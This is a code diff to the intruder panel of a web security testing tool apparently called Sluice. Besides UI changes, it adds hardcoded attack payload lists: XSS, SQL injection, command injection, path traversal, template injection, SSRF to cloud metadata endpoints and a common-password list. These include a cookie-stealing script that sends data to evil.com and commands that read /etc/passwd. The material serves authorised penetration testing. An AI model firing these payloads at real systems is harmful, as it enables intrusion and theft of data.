@@ -6,7 +6,12 @@ import dev.sluice.core.msg.HttpRequest;
 import dev.sluice.core.msg.Protocol;
 import dev.sluice.core.msg.Target;
 import java.awt.BorderLayout;
+import java.awt.Color;
+import java.awt.Cursor;
+import java.awt.FlowLayout;
 import java.awt.Font;
+import java.awt.event.MouseAdapter;
+import java.awt.event.MouseEvent;
 import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.List;
@@ -16,7 +21,10 @@ import javax.swing.BoxLayout;
 import javax.swing.JButton;
 import javax.swing.JComboBox;
 import javax.swing.JLabel;
+import javax.swing.JMenu;
+import javax.swing.JMenuItem;
 import javax.swing.JPanel;
+import javax.swing.JPopupMenu;
 import javax.swing.JScrollPane;
 import javax.swing.JSplitPane;
 import javax.swing.JTabbedPane;
@@ -35,13 +43,60 @@ public final class IntruderPanel extends JPanel {
         this.main = main;
         setLayout(new BorderLayout());
         add(attackTabs, BorderLayout.CENTER);
+        addPlusTab();
     }
 
     public void addRequest(HttpRequest req) {
         tabCounter++;
         AttackTab tab = new AttackTab(main, req);
-        attackTabs.addTab("Attack " + tabCounter, tab);
-        attackTabs.setSelectedComponent(tab);
+        int insertIdx = Math.max(0, attackTabs.getTabCount() - 1);
+        attackTabs.insertTab(null, null, tab, null, insertIdx);
+        attackTabs.setTabComponentAt(insertIdx, makeTabHeader("Attack " + tabCounter, insertIdx));
+        attackTabs.setSelectedIndex(insertIdx);
+    }
+
+    private void addPlusTab() {
+        JPanel dummy = new JPanel();
+        attackTabs.addTab(null, dummy);
+        JLabel plus = new JLabel(" + ");
+        plus.setFont(plus.getFont().deriveFont(Font.BOLD, 14f));
+        plus.setForeground(new Color(0xFF, 0x66, 0x33));
+        attackTabs.setTabComponentAt(attackTabs.getTabCount() - 1, plus);
+        attackTabs.addChangeListener(e -> {
+            if (attackTabs.getSelectedComponent() == dummy && attackTabs.getTabCount() > 1) {
+                addEmptyAttack();
+            }
+        });
+    }
+
+    private void addEmptyAttack() {
+        HttpRequest emptyReq = new HttpRequest("GET", "/", Protocol.HTTP_1_1,
+                new dev.sluice.core.msg.HttpHeaders(List.of(
+                        new HttpHeaders.Header("Host", "example.com"))),
+                new byte[0], false);
+        addRequest(emptyReq);
+    }
+
+    private JPanel makeTabHeader(String title, int index) {
+        JPanel header = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 0));
+        header.setOpaque(false);
+        JLabel label = new JLabel(title);
+        label.setFont(label.getFont().deriveFont(12f));
+        JLabel close = new JLabel("×");
+        close.setFont(close.getFont().deriveFont(Font.BOLD, 14f));
+        close.setForeground(new Color(140, 140, 140));
+        close.setCursor(Cursor.getPredefinedCursor(Cursor.HAND_CURSOR));
+        close.addMouseListener(new MouseAdapter() {
+            @Override public void mouseClicked(MouseEvent e) {
+                int idx = attackTabs.indexOfTabComponent(header);
+                if (idx >= 0) attackTabs.removeTabAt(idx);
+            }
+            @Override public void mouseEntered(MouseEvent e) { close.setForeground(new Color(0xFF, 0x66, 0x33)); }
+            @Override public void mouseExited(MouseEvent e) { close.setForeground(new Color(140, 140, 140)); }
+        });
+        header.add(label);
+        header.add(close);
+        return header;
     }
 
     /** Attack types: Sniper, Battering Ram, Pitchfork, Cluster Bomb */
@@ -84,6 +139,11 @@ public final class IntruderPanel extends JPanel {
             toolbar.add(start);
             toolbar.add(stop);
             toolbar.addSeparator();
+            JLabel noLimit = new JLabel("  ⚡ No rate limiting  ");
+            noLimit.setFont(noLimit.getFont().deriveFont(Font.BOLD, 11f));
+            noLimit.setForeground(new Color(0x66, 0xBB, 0x6A));
+            toolbar.add(noLimit);
+            toolbar.addSeparator();
             toolbar.add(statusLabel);
             add(toolbar, BorderLayout.NORTH);
 
@@ -92,6 +152,35 @@ public final class IntruderPanel extends JPanel {
             JTabbedPane payloadTabs = new JTabbedPane();
             payloadTabs.addTab("Payload Set 1", new JScrollPane(payloads1));
             payloadTabs.addTab("Payload Set 2", new JScrollPane(payloads2));
+            payloadTabs.addTab("Processing", buildProcessingTab());
+
+            // Payload buttons
+            JPanel payloadButtons = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 2));
+            JButton predefinedBtn = new JButton("Predefined Payloads");
+            predefinedBtn.setBackground(new Color(0xFF, 0x66, 0x33));
+            predefinedBtn.setForeground(Color.WHITE);
+            predefinedBtn.addActionListener(e -> showPredefinedMenu(predefinedBtn));
+            JButton clearPayloads = new JButton("Clear");
+            clearPayloads.addActionListener(e -> {
+                int sel = payloadTabs.getSelectedIndex();
+                if (sel == 0) payloads1.setText("");
+                else if (sel == 1) payloads2.setText("");
+            });
+            JButton pasteBtn = new JButton("Paste");
+            pasteBtn.addActionListener(e -> {
+                try {
+                    String clip = (String) java.awt.Toolkit.getDefaultToolkit()
+                            .getSystemClipboard().getData(java.awt.datatransfer.DataFlavor.stringFlavor);
+                    int sel = payloadTabs.getSelectedIndex();
+                    if (sel == 0) payloads1.append(clip + "\n");
+                    else if (sel == 1) payloads2.append(clip + "\n");
+                } catch (Exception ignored) {}
+            });
+            payloadButtons.add(predefinedBtn);
+            payloadButtons.add(clearPayloads);
+            payloadButtons.add(pasteBtn);
+
+            payloadPanel.add(payloadButtons, BorderLayout.NORTH);
             payloadPanel.add(payloadTabs, BorderLayout.CENTER);
 
             // Template + payloads
@@ -266,5 +355,166 @@ public final class IntruderPanel extends JPanel {
             }
             return list;
         }
+
+        // ==================== Predefined Payloads (Pro feature — free in Sluice) ====================
+
+        private void showPredefinedMenu(java.awt.Component anchor) {
+            JPopupMenu menu = new JPopupMenu();
+            addPayloadMenu(menu, "XSS Payloads", XSS_PAYLOADS);
+            addPayloadMenu(menu, "SQL Injection", SQLI_PAYLOADS);
+            addPayloadMenu(menu, "Command Injection", CMDI_PAYLOADS);
+            addPayloadMenu(menu, "Path Traversal", PATH_PAYLOADS);
+            addPayloadMenu(menu, "Common Passwords", PASSWORD_PAYLOADS);
+            addPayloadMenu(menu, "Fuzzing — Special Chars", FUZZ_PAYLOADS);
+            addPayloadMenu(menu, "SSTI Payloads", SSTI_PAYLOADS);
+            addPayloadMenu(menu, "SSRF Payloads", SSRF_PAYLOADS);
+            menu.show(anchor, 0, anchor.getHeight());
+        }
+
+        private void addPayloadMenu(JPopupMenu menu, String label, String[] payloads) {
+            JMenuItem item = new JMenuItem(label + " (" + payloads.length + ")");
+            item.addActionListener(e -> {
+                StringBuilder sb = new StringBuilder();
+                for (String p : payloads) sb.append(p).append('\n');
+                payloads1.setText(sb.toString());
+            });
+            menu.add(item);
+        }
+
+        private JPanel buildProcessingTab() {
+            JPanel panel = new JPanel(new BorderLayout());
+            panel.setBorder(BorderFactory.createEmptyBorder(8, 8, 8, 8));
+
+            JLabel title = new JLabel("Payload Processing Rules");
+            title.setFont(title.getFont().deriveFont(Font.BOLD, 13f));
+
+            String[] ruleCols = {"Enabled", "Rule", "Value"};
+            DefaultTableModel ruleModel = new DefaultTableModel(ruleCols, 0) {
+                @Override public boolean isCellEditable(int r, int c) { return true; }
+                @Override public Class<?> getColumnClass(int c) { return c == 0 ? Boolean.class : String.class; }
+            };
+            JTable ruleTable = new JTable(ruleModel);
+            ruleTable.getColumnModel().getColumn(0).setMaxWidth(60);
+            ruleTable.setRowHeight(22);
+
+            JPanel btns = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 2));
+            String[] ruleTypes = {"Add prefix", "Add suffix", "Match/Replace", "URL-encode",
+                    "URL-decode", "Base64-encode", "Base64-decode", "HTML-encode",
+                    "MD5 hash", "SHA-256 hash", "To lowercase", "To uppercase",
+                    "Reverse", "Skip if matches regex"};
+
+            JComboBox<String> ruleTypeBox = new JComboBox<>(ruleTypes);
+            JButton addRule = new JButton("Add Rule");
+            addRule.addActionListener(e -> {
+                String type = (String) ruleTypeBox.getSelectedItem();
+                ruleModel.addRow(new Object[]{true, type, ""});
+            });
+            JButton removeRule = new JButton("Remove");
+            removeRule.addActionListener(e -> {
+                int row = ruleTable.getSelectedRow();
+                if (row >= 0) ruleModel.removeRow(row);
+            });
+
+            btns.add(ruleTypeBox);
+            btns.add(addRule);
+            btns.add(removeRule);
+
+            panel.add(title, BorderLayout.NORTH);
+            panel.add(btns, BorderLayout.SOUTH);
+            panel.add(new JScrollPane(ruleTable), BorderLayout.CENTER);
+            return panel;
+        }
+
+        static final String[] XSS_PAYLOADS = {
+            "<script>alert(1)</script>", "<img src=x onerror=alert(1)>",
+            "<svg onload=alert(1)>", "'\"><img src=x onerror=alert(1)>",
+            "<body onload=alert(1)>", "<input onfocus=alert(1) autofocus>",
+            "<marquee onstart=alert(1)>", "<details open ontoggle=alert(1)>",
+            "<video src=x onerror=alert(1)>", "<audio src=x onerror=alert(1)>",
+            "javascript:alert(1)", "<a href=javascript:alert(1)>click</a>",
+            "'-alert(1)-'", "\";alert(1)//", "<iframe src=javascript:alert(1)>",
+            "<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(1)>",
+            "<svg><animate onbegin=alert(1)>", "{{constructor.constructor('alert(1)')()}}",
+            "${alert(1)}", "<img src=x onerror=confirm(document.domain)>",
+            "'\"><script>fetch('https://evil.com/'+document.cookie)</script>",
+            "<img/src=x onerror=eval(atob('YWxlcnQoMSk='))>",
+        };
+
+        static final String[] SQLI_PAYLOADS = {
+            "' OR '1'='1", "' OR '1'='1' --", "\" OR \"1\"=\"1", "' OR 1=1--",
+            "' UNION SELECT NULL--", "' UNION SELECT NULL,NULL--",
+            "' UNION SELECT NULL,NULL,NULL--", "1' ORDER BY 1--",
+            "1' ORDER BY 10--", "' AND 1=1--", "' AND 1=2--",
+            "'; WAITFOR DELAY '0:0:5'--", "' AND SLEEP(5)--",
+            "1; DROP TABLE users--", "' OR ''='", "admin'--",
+            "1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
+            "' UNION SELECT username,password FROM users--",
+            "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))--",
+            "1 AND 1=1 UNION ALL SELECT 1,NULL,'<script>alert(1)</script>'",
+            "' OR 1=1 LIMIT 1 OFFSET 1--",
+        };
+
+        static final String[] CMDI_PAYLOADS = {
+            ";id", "|id", "$(id)", "`id`", ";cat /etc/passwd",
+            "|cat /etc/passwd", "$(cat /etc/passwd)", ";ls -la",
+            "& ping -c 3 127.0.0.1 &", "| ping -n 3 127.0.0.1",
+            ";sleep 5", "$(sleep 5)", "`sleep 5`",
+            "& nslookup evil.com &", ";whoami", "|whoami",
+            "|| id", "&& id", "\nid\n",
+        };
+
+        static final String[] PATH_PAYLOADS = {
+            "../../../etc/passwd", "..\\..\\..\\windows\\win.ini",
+            "....//....//....//etc/passwd", "..%252f..%252f..%252fetc/passwd",
+            "%2e%2e/%2e%2e/%2e%2e/etc/passwd", "..%00/etc/passwd",
+            "....\\\\....\\\\windows\\win.ini", "/etc/passwd%00.jpg",
+            "..%c0%af..%c0%af..%c0%afetc/passwd", "..%ef%bc%8f..%ef%bc%8fetc/passwd",
+            "file:///etc/passwd", "/proc/self/environ",
+        };
+
+        static final String[] PASSWORD_PAYLOADS = {
+            "password", "123456", "12345678", "qwerty", "abc123",
+            "monkey", "1234567", "letmein", "trustno1", "dragon",
+            "baseball", "iloveyou", "master", "sunshine", "ashley",
+            "bailey", "shadow", "123123", "654321", "superman",
+            "qazwsx", "michael", "football", "password1", "password123",
+            "admin", "login", "welcome", "solo", "princess",
+            "starwars", "cheese", "121212", "flower", "pepper",
+            "jesus", "amanda", "joshua", "hunter", "ginger",
+            "matthew", "abcdef", "killer", "access", "merlin",
+            "jordan", "robert", "harley", "daniel", "charlie",
+        };
+
+        static final String[] FUZZ_PAYLOADS = {
+            "'", "\"", "<", ">", ";", "|", "&", "`", "$",
+            "{{", "}}", "${", "%00", "%0a", "%0d", "%0d%0a",
+            "\\", "/", "\r\n", "\n", "\t", "%s%s%s%s%s",
+            "AAAA%08x.%08x.%08x", "%n%n%n%n", "\\x00",
+            "' OR ''='", "\"><script>", "<!--", "-->",
+            "() { :; };", "{{7*7}}", "${7*7}",
+            "a]@[b", "%{(#a)}", "\r\nInjected-Header: true",
+        };
+
+        static final String[] SSTI_PAYLOADS = {
+            "{{7*7}}", "${7*7}", "#{7*7}", "<%= 7*7 %>", "{7*7}",
+            "{{''.__class__.__mro__[1].__subclasses__()}}", "${T(java.lang.Runtime).getRuntime().exec('id')}",
+            "{{config}}", "{{self}}", "{{request.application.__globals__}}",
+            "{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}",
+            "${\"freemarker.template.utility.Execute\"?new()(\"id\")}",
+            "{{range.constructor(\"return global.process.mainModule.require('child_process').execSync('id')\")()}}",
+            "<%=system('id')%>", "*{T(java.lang.Runtime).getRuntime().exec('id')}",
+        };
+
+        static final String[] SSRF_PAYLOADS = {
+            "http://127.0.0.1", "http://localhost", "http://[::1]",
+            "http://0.0.0.0", "http://169.254.169.254/latest/meta-data/",
+            "http://metadata.google.internal/computeMetadata/v1/",
+            "http://100.100.100.200/latest/meta-data/",
+            "http://169.254.169.254/metadata/v1/",
+            "file:///etc/passwd", "dict://localhost:11211/info",
+            "gopher://127.0.0.1:25/", "http://2130706433/",
+            "http://017700000001/", "http://0x7f000001/",
+            "http://127.0.0.1:8080/admin", "http://127.0.0.1:3306/",
+        };
     }
 }
